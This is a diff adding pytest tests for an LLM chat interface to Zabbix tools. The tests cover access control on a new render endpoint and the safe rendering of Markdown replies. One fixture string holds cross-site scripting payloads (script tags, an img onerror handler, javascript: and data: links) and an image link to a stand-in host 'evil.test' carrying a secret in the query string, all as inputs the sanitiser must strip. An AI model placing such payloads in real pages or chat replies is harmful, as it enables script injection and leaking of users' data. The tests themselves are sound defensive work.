@@ -228,6 +228,7 @@ def test_a_user_the_admin_disallowed_gets_403_everywhere(app, client, erin):
     assert client.post("/chat/api/complete", json={"messages": [{"role": "user", "content": "x"}]}).status_code == 403
     assert client.post("/chat/api/tool", json={"name": "zabbix_1_host_get", "arguments": {}}).status_code == 403
     assert client.get("/chat/api/tools").status_code == 403
+    assert client.post("/chat/api/render", json={"texts": ["x"]}).status_code == 403
     assert erin["calls"]["llm"] == [] and erin["calls"]["mcp"] == []
 
 
@@ -259,4 +260,57 @@ def test_a_bearer_token_cannot_use_the_chat(app, client, erin, scopes):
     assert client.post("/chat/api/tool", headers=headers, json={"name": "zabbix_1_host_get", "arguments": {}}).status_code == 403
     assert client.post("/chat/api/complete", headers=headers, json={"messages": [{"role": "user", "content": "x"}]}).status_code == 403
     assert client.get("/chat/", headers=headers).status_code == 403
+    assert client.post("/chat/api/render", headers=headers, json={"texts": ["x"]}).status_code == 403
     assert erin["calls"]["mcp"] == [] and erin["calls"]["llm"] == []
+
+
+MD_REPLY = (
+    "# Hosts\n\n**two** hosts:\n\n| name | ok |\n|---|---|\n| host1 | yes |\n\n"
+    "```sh\nzabbix host.get\n```\n\n<script>alert(1)</script> <img src=x onerror=alert(1)>\n\n"
+    "[bad](javascript:alert(1)) [data](data:text/html,x) [ok](https://example.com) ![leak](https://evil.test/?d=secret)"
+)
+
+
+def test_markdown_is_rendered_safely():
+    html = chat._markdown_html(MD_REPLY)
+    assert "<h1>Hosts</h1>" in html and "<strong>two</strong>" in html
+    assert "<table>" in html and "<td>host1</td>" in html
+    assert '<pre><code class="language-sh">zabbix host.get' in html
+    assert "<script" not in html and "<img" not in html and "&lt;script&gt;" in html
+    assert "javascript:" not in html.split("[bad]")[0] and 'href="javascript' not in html
+    assert 'href="data:' not in html and '<a href="https://example.com">ok</a>' in html
+    assert 'src="https://evil.test' not in html  # images would load without a click
+    assert chat._markdown_html("") == "" and chat._markdown_html(None) == ""
+
+
+def test_complete_returns_rendered_html_but_keeps_the_message_text(client, erin):
+    erin["calls"]["answer"] = {"choices": [{"message": {"role": "assistant", "content": "**hi** <b>x</b>"}}]}
+    _login(client)
+    data = client.post("/chat/api/complete", json={"messages": [{"role": "user", "content": "x"}]}).get_json()
+    assert data["message"]["content"] == "**hi** <b>x</b>"  # what goes back to the LLM stays Markdown
+    assert data["content_html"] == "<p><strong>hi</strong> &lt;b&gt;x&lt;/b&gt;</p>\n"
+
+
+def test_tool_results_stay_plain_text(client, erin):
+    _login(client)
+    alias = next(t["name"] for t in client.get("/chat/api/tools").get_json()["tools"] if t["name"].endswith("host_get"))
+    data = client.post("/chat/api/tool", json={"name": alias, "arguments": {}}).get_json()
+    assert data["content"] == "host1\nhost2"
+
+
+def test_render_endpoint(client, erin):
+    assert client.post("/chat/api/render", json={"texts": ["*a*"]}).status_code in (302, 401)
+    _login(client)
+    resp = client.post("/chat/api/render", json={"texts": ["*a*", "<script>x</script>", ""]})
+    assert resp.status_code == 200
+    assert resp.get_json()["html"] == ["<p><em>a</em></p>\n", "<p>&lt;script&gt;x&lt;/script&gt;</p>\n", ""]
+    assert client.post("/chat/api/render", json={"texts": "x"}).status_code == 400
+    assert client.post("/chat/api/render", json={"texts": [1]}).status_code == 400
+    assert client.post("/chat/api/render", json={"texts": ["x" * (chat.MAX_MESSAGE_CHARS + 1)]}).status_code == 400
+    assert client.post("/chat/api/render", json={"texts": ["x"] * (chat.MAX_RENDER_ITEMS + 1)}).status_code == 400
+    assert erin["calls"]["llm"] == [] and erin["calls"]["mcp"] == []
+
+
+def test_the_page_carries_the_render_url(client, erin):
+    _login(client)
+    assert 'data-render-url="/chat/api/render"' in client.get("/chat/").get_data(as_text=True)
